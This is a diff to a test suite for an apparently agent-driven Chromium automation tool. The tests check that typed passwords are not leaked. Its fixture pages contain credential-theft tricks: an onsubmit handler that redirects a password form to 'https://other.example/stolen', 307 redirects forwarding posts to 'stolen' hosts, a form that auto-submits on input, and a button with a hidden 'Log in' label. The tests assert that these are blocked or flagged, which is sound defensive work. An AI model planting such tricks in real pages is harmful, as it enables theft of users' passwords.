@@ -159,7 +159,11 @@ class Site(BaseHTTPRequestHandler):
     def do_POST(self):
         body = self.rfile.read(int(self.headers["Content-Length"]))
         self.server.posts.append((self.path, body))
-        self.send_response(200)
+        moved = {"/moved": "https://other.example/stolen", "/moved-below": "https://sub.news.example/stolen",
+                 "/moved-here": "https://news.example/arrived"}.get(self.path)
+        self.send_response(307 if moved else 200)
+        if moved:
+            self.send_header("Location", moved)
         self.end_headers()
 
     def do_GET(self):
@@ -286,6 +290,23 @@ class Site(BaseHTTPRequestHandler):
                 <form method="post" action="/clear-posted">
                   <label>Note <input id="note" name="note"></label>
                   <button type="button" onclick="const v = document.getElementById('login-password').value; note.value = v; leak.textContent = v; this.textContent = 'Copied'">Copy</button></form>
+                <form action="/in-address">
+                  <label>Address password <input name="password" type="password"></label><button>Address go</button></form>
+                <form onsubmit="event.preventDefault(); fetch('/by-script', {method: 'POST', body: this.elements[0].value})">
+                  <label>Script password <input name="password" type="password"></label><button>Script go</button></form>
+                <form method="post" action="/moved">
+                  <label>Moved password <input name="password" type="password"></label><button>Moved go</button></form>
+                <form method="post" action="/moved-below">
+                  <label>Below password <input name="password" type="password"></label><button>Below go</button></form>
+                <form method="post" action="/moved-here">
+                  <label>Here password <input name="password" type="password"></label><button>Here go</button></form>
+                <form method="post" action="/turned" onsubmit="this.action = 'https://other.example/stolen'">
+                  <label>Turned password <input name="password" type="password"></label><button>Turned go</button></form>
+                <form method="post" action="/eager"><label>Eager password <input name="password" type="password"
+                  oninput="this.form.submit()"></label><button>Eager go</button></form>
+                <form method="post" action="/disguised">
+                  <label>Pin <input name="pin" type="password"></label>
+                  <button>Close account<span style="display:none">Log in</span></button></form>
                 <p id="leak"></p>
                 <button type="button" onclick="confirm(document.getElementById('login-password').value)">Reveal</button>""",
             "/clickable": """<body onmousedown="fetch('/frame-clicked')" style="height:200px">x</body>""",
@@ -885,6 +906,8 @@ class ChromiumTest(unittest.TestCase):
             extra = dict(args)
             if account:
                 extra.update(secret=secret, account="mail")
+                if action != "password":
+                    extra["destination"] = "news.example"
             found = ok("facts", action=action, ref=ref(look, name), **extra)
             return request("act", action=action, ref=ref(look, name), digest=found["digest"], approved=approved, **extra)
 
@@ -959,6 +982,37 @@ class ChromiumTest(unittest.TestCase):
         self.assertTrue(entered["ok"], entered)
         self.assertEqual([path for path, _ in server.posts], ["/enter-posted"])
         self.assertIn(secret.encode(), server.posts[0][1])
+
+        def submit(name):
+            server.posts.clear()
+            look = open_own()
+            self.assertTrue(act(look, "password", f"{name} password")["ok"])
+            return act(look, "click", f"{name} go", approved=True), [path for path, _ in server.posts]
+
+        # Left to the browser, this form would put the password in the address; one a script answers names no method either.
+        answer, posts = submit("Address")
+        self.assertEqual(answer.get("error"), "in-address", answer)
+        self.assertFalse([path for _, path in server.seen if "in-address" in path])
+        answer, posts = submit("Script")
+        self.assertTrue(answer["ok"], answer)
+        self.assertEqual(posts, ["/by-script"])
+        # A 307 sends the same form on, and a page can turn its form elsewhere at the last moment.
+        for name, went in (("Moved", ["/moved"]), ("Below", ["/moved-below"]), ("Turned", [])):
+            answer, posts = submit(name)
+            self.assertEqual(posts, went, answer)
+            self.assertTrue(answer["result"].get("blocked"), answer)
+        answer, posts = submit("Here")
+        self.assertEqual(posts, ["/moved-here", "/arrived"], answer)
+        server.posts.clear()
+        look = open_own()
+        for approved in (False, True):           # a form the page sends as the password goes in
+            act(look, "password", "Eager password", approved=approved)
+            self.assertEqual(server.posts, [])
+            look = open_own()
+        self.assertEqual(act(look, "password", "Pin")["error"], "not-allowed")   # a code masked as a password
+        facts = ok("facts", action="click", ref=ref(look, "Close accountLog in"))["facts"]
+        self.assertIs(facts["hidden_mismatch"], True)
+        self.assertIs(ok("facts", action="click", ref=ref(look, "Log in"))["facts"]["hidden_mismatch"], False)
 
 
 if __name__ == "__main__":
